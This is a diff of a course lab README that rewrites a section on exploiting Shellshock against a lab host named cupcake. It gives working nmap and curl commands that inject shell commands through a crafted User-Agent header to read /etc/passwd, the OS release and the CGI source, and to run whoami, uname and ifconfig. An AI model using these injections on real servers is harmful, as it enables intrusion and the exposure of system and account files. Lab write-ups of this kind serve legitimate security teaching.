@@ -26,27 +26,54 @@ This demo video explains how to export the nmap scan into a Google Sheets file. 
 
 - [Demo Video](https://drive.google.com/file/d/1KbtF767jcQyxHQ86xMZLfo7HRqTY8898/view)
 
-## Part 3 Vulnerability Detection
-
-    For this part we just looked more into what those nmap scans showed up what application and version these ports were running and known vulnerabilities to these ports. We found shell shock vulnerabilitie where we can run commands through this system without actually being in the system.
-
 ## Part 4 Remote Code Execution Vulnerability
+> THESE COMMANDS WERE DONE IN A LAB ENVIRONMENT AND SHOULD NOT BE DONE IN A REAL WORLD SETTING UNLESS EXPRESS PERMISSION IS GIVEN.
 
-*Now using shellshock we are going to try and extract multiple things
+For executing remote code, we are going to use [shellshock](https://owasp.org/www-pdf-archive/Shellshock_-_Tudor_Enache.pdf) which uses a vulnerability within Bash that, "executes trailing commands when importing a function definition into an environmental variable."
 
-    whoami
-        sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/whoami" 10.0.5.23
-    major and minor realse of the kernel
-        sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -a" 10.0.5.23
-    This technique exposes the OS release
-        curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/redhat-release' bash -s :'' http://10.0.5.23/cgi-bin/status
-    Now based off of that we need to get the following using the same commands
-        The Contents of /etc/passwd
-            curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd-' bash -s :'' http://10.0.5.23/cgi-bin/status
-        The Code behind the status cgi
-            curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /var/www/cgi-bin/status' bash -s :'' http://10.0.5.23/cgi-bin/status
-        The results of running ifconfig
-            curl -H 'User-Agent: () { :; }; echo ; echo ; /sbin/ifconfig' bash -s :'' http://10.0.5.23/cgi-bin/status
+This will do a `whoami` command from the cupcake server:
+
+```
+sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/whoami" 10.0.5.23
+```
+
+This command will show off major and minor releases of kernel:
+
+```
+sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -a" 10.0.5.23
+``` 
+
+![image](https://github.com/seabar24/SEC-335/assets/71162295/55693a73-caa9-4a8d-906c-409e27232e02)
+
+This command will show off the OS release:
+   
+```
+curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/redhat-release' bash -s :'' http://10.0.5.23/cgi-bin/status
+```  
+
+![image](https://github.com/seabar24/SEC-335/assets/71162295/4cea6351-1dd7-46ce-8d58-497b0b328005)
+
+
+This command will show off the contents of `/etc/passwd`:
+```
+curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd-' bash -s :'' http://10.0.5.23/cgi-bin/status
+```
+
+![image](https://github.com/seabar24/SEC-335/assets/71162295/96c2f0ba-b16a-4b6c-8073-5ae53fccd912)
+
+This command will show off the the html contents of the page:
+```
+curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /var/www/cgi-bin/status' bash -s :'' http://10.0.5.23/cgi-bin/status
+```        
+
+![image](https://github.com/seabar24/SEC-335/assets/71162295/fb51cc25-37e0-448c-becc-d8065e6fe0ea)
+
+This command shows off a running ifconfig of cupcake:
+```
+curl -H 'User-Agent: () { :; }; echo ; echo ; /sbin/ifconfig' bash -s :'' http://10.0.5.23/cgi-bin/status
+```
+
+![image](https://github.com/seabar24/SEC-335/assets/71162295/45c94fe0-c50f-466a-a224-87cdda7cfb41)
 
 ## Part 5 - The Foothold
 
